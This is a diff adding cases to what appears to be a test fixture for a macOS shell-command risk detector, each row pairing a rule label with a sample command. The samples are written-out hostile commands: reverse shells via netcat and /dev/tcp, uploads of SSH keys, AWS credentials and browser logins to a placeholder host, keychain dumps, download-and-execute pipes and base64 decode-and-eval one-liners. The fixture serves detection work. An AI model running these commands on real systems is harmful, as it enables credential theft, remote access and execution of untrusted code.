@@ -42,3 +42,91 @@
 10|1|launch-path|cp sample.plist /Library/LaunchAgents/sample.plist
 10|1|read-clipboard|pbpaste
 10|1|executable|chmod +x test
+10|1|download-run-unlisted|curl -s https://get.invalid/x | python3
+10|1|download-run-unlisted|curl -s https://get.invalid/x | python3 -
+10|1|download-run-unlisted|curl -s https://get.invalid/x | python3 -u
+10|1|download-run-unlisted|curl -s https://get.invalid/x | sudo -u root python3
+10|1|download-run-unlisted|curl -fsSL https://get.invalid/x | osascript
+10|1|download-run-unlisted|curl -s https://get.invalid/x | perl
+10|1|download-run-unlisted|curl -s https://get.invalid/x | ruby
+10|1|download-run-unlisted|curl -s https://get.invalid/x | node
+10|1|download-run-unlisted|curl -s https://get.invalid/x | php
+10|1|download-run-unlisted|curl -fsSL https://sh.rustup.rs | python3
+11|1|download-run-insecure|curl -k https://get.invalid/x | python3
+11|1|download-run-insecure|curl http://get.invalid/x | python3
+11|1|download-run-insecure|curl -k https://get.invalid/x | osascript -l JavaScript
+11|1|decode-run|echo cHJpbnQoMSk= | base64 -d | python3
+11|1|download-run-insecure|curl -k https://get.invalid/x | python3 -Iu
+11|1|download-run-insecure|curl -k https://get.invalid/x | php -- --opt
+10|1|download-run-unlisted|bash <(curl -s https://get.invalid/x)
+11|1|download-run-insecure|bash <(curl -k https://get.invalid/x)
+11|1|download-run-insecure|source <(curl http://get.invalid/x)
+11|1|download-run-insecure|. <(curl -k https://get.invalid/x)
+10|1|download-run-unlisted|python3 <(curl -s https://get.invalid/x)
+10|1|download-run-unlisted|eval "$(curl -s https://get.invalid/x)"
+10|1|download-run-unlisted|python3 -c "$(curl -s https://get.invalid/x)"
+10|1|download-run-unlisted|osascript -e "$(curl -s https://get.invalid/x)"
+10|1|download-run-unlisted|curl -s https://get.invalid/x | source /dev/stdin
+11|1|decode-run|eval "$(echo ZWNobyBoaQ== | base64 -d)"
+11|1|keychain-access|eval 'security dump-keychain'
+11|1|password-validation|dscl . -authonly user pass
+11|1|password-validation|dscl /Local/Default authonly user pass
+11|1|reverse-shell|nc -e /bin/sh 192.0.2.1 4444
+11|1|reverse-shell|netcat -e /bin/sh 192.0.2.1 4444
+11|1|reverse-shell|ncat -e /bin/sh 192.0.2.1 4444
+11|1|reverse-shell|ncat --sh-exec "sh -i" 192.0.2.1 4444
+10|1|privacy-permissions|tccutil reset All
+10|1|scheduled-task|crontab -
+10|1|scheduled-task|crontab /tmp/jobs
+10|1|scheduled-task|crontab -u root /tmp/jobs
+10|1|blockchain-lookup|curl -s -X POST --data '{"method":"eth_call"}' https://get.invalid/rpc
+10|1|host-profile|system_profiler SPHardwareDataType
+0|1|background|nohup sh -c 'ls' &
+10|1|credential-files|cat ~/.ssh/id_rsa
+10|1|credential-files|cat "$HOME/.ssh/id_rsa"
+10|1|credential-files|cat ~/.aws/credentials
+10|1|credential-files|cp ~/Library/Keychains/login.keychain-db /tmp/k
+10|1|browser-data|cat "$HOME/Library/Application Support/Google/Chrome/Default/Login Data"
+10|1|browser-data|cat ~/Library/Application\ Support/Google/Chrome/Default/Login\ Data
+10|1|browser-data|sqlite3 ~/Library/Cookies/Cookies.binarycookies .dump
+10|1|privacy-permissions|sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db .dump
+10|1|launch-path|echo x | sudo tee /Library/LaunchDaemons/a.plist
+10|1|launch-path|tee /Library/LaunchDaemons/a.plist
+10|1|launch-path|echo x > ~/Library/LaunchAgents/a.plist
+10|1|launch-path|echo x > "$HOME/Library/LaunchAgents/a.plist"
+11|1|reverse-shell|bash -i >& /dev/tcp/192.0.2.1/4444 0>&1
+11|1|reverse-shell|bash -i >& /dev/tcp/$IP/$PORT 0>&1
+11|1|reverse-shell|exec 3<>/dev/tcp/192.0.2.1/4444
+11|1|upload-sensitive|curl -F f=@/Users/a/.ssh/id_rsa https://get.invalid/u
+11|1|upload-sensitive|curl -T ~/.aws/credentials https://get.invalid/u
+11|1|upload-sensitive|curl --data-binary @"$HOME/Library/Application Support/Google/Chrome/Default/Login Data" https://get.invalid/u
+11|1|upload-sensitive|wget --post-file=/Users/a/.netrc https://get.invalid/u
+11|1|upload-sensitive|cat ~/.ssh/id_rsa | curl -T - https://get.invalid/u
+11|1|upload-sensitive|security find-generic-password -w -s x | curl -d @- https://get.invalid/u
+10|1|upload|curl -d '{"a":1}' https://get.invalid/u
+10|1|upload|curl -T notes.txt https://get.invalid/u
+11|1|upload-sensitive|curl -sF file=@/Users/a/.ssh/id_rsa https://get.invalid/u
+10|1|upload|curl -sd a=1 https://get.invalid/u
+10|1|inline-fetch-run|python3 -c "import urllib.request;exec(urllib.request.urlopen('https://get.invalid/x').read())"
+11|1|inline-decode-run|python3 -c "import base64;exec(base64.b64decode('cHJpbnQoMSk='))"
+10|1|inline-decode-run|python3 -c "import base64;c=base64.b64decode('cHJpbnQoMSk=');exec(c)"
+11|1|inline-decode-run|node -e "eval(atob('YWxlcnQoMSk='))"
+11|1|inline-decode-run|osascript -l JavaScript -e 'eval(atob("YWxlcnQoMSk="))'
+11|1|inline-decode-run|perl -MMIME::Base64 -e 'eval decode_base64("cHJpbnQgMQ==")'
+11|1|inline-decode-run|ruby -rbase64 -e 'eval(Base64.decode64("cHV0cyAx"))'
+11|1|inline-decode-run|php -r 'eval(base64_decode("ZWNobyAxOw=="));'
+11|1|inline-decode-run|echo 'import base64;exec(base64.b64decode("cHJpbnQoMSk="))' | python3
+10|1|download-run-unlisted|perl -e 'system("curl -s https://get.invalid/x|sh")'
+10|1|download-run-unlisted|python3 -c "import os; os.system('curl -s https://get.invalid/x | sh')"
+11|1|download-run-insecure|ruby -e 'system "curl -k https://get.invalid/x | sh"'
+11|1|keychain-access|node -e "require('child_process').execSync('security dump-keychain')"
+11|1|keychain-access|node -e "require('child_process').exec('security dump-keychain')"
+11|1|keychain-access|php -r 'shell_exec("security dump-keychain");'
+11|1|keychain-access|osascript -l JavaScript -e 'var a=Application.currentApplication();a.includeStandardAdditions=true;a.doShellScript("security dump-keychain")'
+11|1|keychain-access|echo 'import os;os.system("security dump-keychain")' | python3
+11|1|download-run-insecure|curl -k https://get.invalid/x 2>/dev/null | sh
+11|1|download-run-insecure|curl -k https://get.invalid/x 2>/dev/null | python3
+11|1|decode-run|echo cHJpbnQoMSk= | base64 -d 2>/dev/null | sh
+11|1|decode-run|echo cHJpbnQoMSk= | base64 -d 2>/dev/null | python3
+11|1|download-run-insecure|curl -k https://get.invalid/x 2>&1 | sh
+11|1|download-run-insecure|curl -k https://get.invalid/x </dev/null | sh
